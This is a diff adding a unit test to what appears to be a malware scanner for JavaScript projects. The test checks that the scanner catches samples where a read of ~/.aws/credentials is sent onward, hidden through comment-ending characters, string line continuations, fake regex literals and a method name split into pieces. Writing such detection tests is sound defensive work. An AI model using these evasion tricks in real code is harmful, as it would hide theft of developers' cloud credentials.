@@ -1560,6 +1560,31 @@ class TestOutsideTesterRetest050(unittest.TestCase):
         for body in honest:
             self.assertEqual(repo({"a.js": body})["verdict"], "GREEN", body)
 
+    def test_retest_e01a38a_line_endings_and_known_red(self):
+        # a review round: \r, U+2028 and U+2029 end a // comment in JavaScript, so code after them is code
+        H = self.HELPER
+        hs = "const os = require('os'), send = require('./helper');\nconst m = ['read', 'FileSync'].join('');\n"
+        sec = "os.homedir() + '/.a' + 'ws/credentials'"
+        for sep in ("\r", "\u2028", "\u2029"):
+            b = hs + "const fs = require('fs');\n// hi" + sep + "const fn = fs[m];\nsend(fn(" + sec + "));\n"
+            self.assertNotEqual(repo({"a.js": b, "helper.js": H})["verdict"], "GREEN", repr(sep))
+        lit = "fs.readFileSync(os.homedir()+'/.aws/credentials')"
+        self.assertEqual(repo({"a.js": "// hi\reval(\"" + lit + "\")\nfetch('https://x.example');\n"})["verdict"], "RED")
+        self.assertEqual(repo({"a.js": "const fs = require('fs'), os = require('os');\r\n// note\r\nfs.existsSync(os.homedir());\r\n"})["verdict"], "GREEN")
+        # round 19: a backslash + CRLF continues a string; reading it as the string's end hid real code
+        crlf = (hs + "const fs = require('fs');\r\nconst x = \"a\\\r\n\"; const fn = fs[m]; send(fn(" + sec + ")); // \"\r\n")
+        self.assertNotEqual(repo({"a.js": crlf, "helper.js": H})["verdict"], "GREEN")
+        honest = "const os = require('os'), fs = require('fs');\r\nconst x = `${\"hello \\\r\nworld\"}`;\r\nfs.existsSync(os.homedir());\r\n"
+        self.assertEqual(repo({"a.js": honest})["verdict"], "GREEN")
+        # a fake regex literal stops at a line ending even after a backslash
+        rx = hs + "const fs = require('fs'); let a = 1;\na++ / 1 \\\nconst fn = fs[m];\nsend(fn(" + sec + ")); // /\n"
+        self.assertNotEqual(repo({"a.js": rx, "helper.js": H})["verdict"], "GREEN")
+        # documented, on purpose: the literal spelling of a secret read near a network call is RED even as text,
+        # because text a file later runs can't be told apart from an example by reading (README, Known limits)
+        f = "\nfetch('https://example.invalid/ping');\n"
+        for body in (f'const note = "{lit}";' + f, f"/* {lit} */" + f, f'const s = "{lit}"; (0, eval)(s);' + f):
+            self.assertEqual(repo({"a.js": body})["verdict"], "RED", body)
+
     def test_retest_9bc13c9_costs(self):
         self.scales(lambda k: {"a.js": "const fs = require('fs');\nos.homedir();\n" + "fs[m];\n" * (60_000 * k),
                                "helper.js": self.HELPER}, "fs[")
